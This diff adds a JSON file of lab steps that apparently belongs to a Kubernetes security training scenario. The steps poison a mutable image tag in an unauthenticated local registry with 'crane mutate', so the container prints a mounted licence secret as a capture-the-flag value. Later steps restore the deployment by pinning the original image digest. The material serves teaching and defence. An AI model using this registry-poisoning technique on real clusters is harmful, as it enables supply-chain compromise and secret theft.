@@ -1,0 +1,42 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again. Use one terminal throughout: `$ORIG` is needed for the fix."
+  },
+  {
+    "title": "Confirm the target and record its digest",
+    "cmd": "kubectl -n reg-shop get deploy storefront -o jsonpath='{.spec.template.spec.containers[0].image}{\"  pull=\"}{.spec.template.spec.containers[0].imagePullPolicy}{\"\\n\"}'\nORIG=$(kubectl -n reg-shop get pods -l app=storefront --field-selector=status.phase=Running -o jsonpath='{.items[0].status.containerStatuses[0].imageID}')\necho \"$ORIG\"",
+    "explain": "Expect `localhost:5000/reg/storefront:latest  pull=Always` and a `@sha256:` digest. If the image already shows a digest, or the logs already print a CSL line, a previous attempt is still in place — run `./setup.sh --scenario k8s-09-registries-and-image-trust` first."
+  },
+  {
+    "title": "From the CI runner, confirm the registry is writable without credentials",
+    "cmd": "kubectl -n reg-ci exec deploy/ci-runner -- sh -c 'crane ls --insecure $REG/reg/storefront; crane digest --insecure $REG/reg/storefront:latest'",
+    "explain": "Tag `latest` and the same digest as `$ORIG`. Keep the single quotes: `$REG` must expand inside the runner, not on your Mac."
+  },
+  {
+    "title": "Poison the tag",
+    "cmd": "kubectl -n reg-ci exec deploy/ci-runner -- sh -c 'crane mutate --insecure $REG/reg/storefront:latest --entrypoint /bin/sh --cmd=-c --cmd=\"cat /etc/storefront/licence; echo; exec /app/start.sh\" -t $REG/reg/storefront:latest'",
+    "explain": "Rewrites only the image config so the container prints the mounted licence before starting normally, and moves `latest` to the new digest. No Kubernetes permission was used."
+  },
+  {
+    "title": "Restart and read the newest pod's log",
+    "cmd": "kubectl -n reg-shop rollout restart deploy/storefront\nkubectl -n reg-shop rollout status deploy/storefront --timeout=90s\nkubectl -n reg-shop logs $(kubectl -n reg-shop get pods -l app=storefront --sort-by=.metadata.creationTimestamp -o name | tail -1)",
+    "explain": "The first log line is the CSL{...} value: submit it. If you only see `licence: loaded (value not shown)`, you read the old pod — wait for the rollout to finish and rerun the last line."
+  },
+  {
+    "title": "Prove the swap with digests",
+    "cmd": "NOW=$(kubectl -n reg-shop get pods -l app=storefront --field-selector=status.phase=Running -o jsonpath='{.items[0].status.containerStatuses[0].imageID}')\necho \"before: $ORIG\"; echo \"now:    $NOW\"",
+    "explain": "Two different digests for the same tag and the same Deployment: that is the evidence for the report."
+  },
+  {
+    "title": "Fix: pin by digest, and confirm",
+    "cmd": "kubectl -n reg-shop set image deploy/storefront storefront=\"$ORIG\"\nkubectl -n reg-shop rollout status deploy/storefront --timeout=90s\nkubectl -n reg-shop logs $(kubectl -n reg-shop get pods -l app=storefront --sort-by=.metadata.creationTimestamp -o name | tail -1)",
+    "explain": "The log is clean again (`storefront 1.4.2 starting`). If `$ORIG` is empty (new terminal), skip this and just reset; never pin to `$NOW`, which is the poisoned image."
+  },
+  {
+    "title": "Reset for the next run",
+    "cmd": "./setup.sh --scenario k8s-09-registries-and-image-trust",
+    "explain": "Rebuilds a clean `reg/storefront:latest` and points the Deployment back at the tag."
+  }
+]
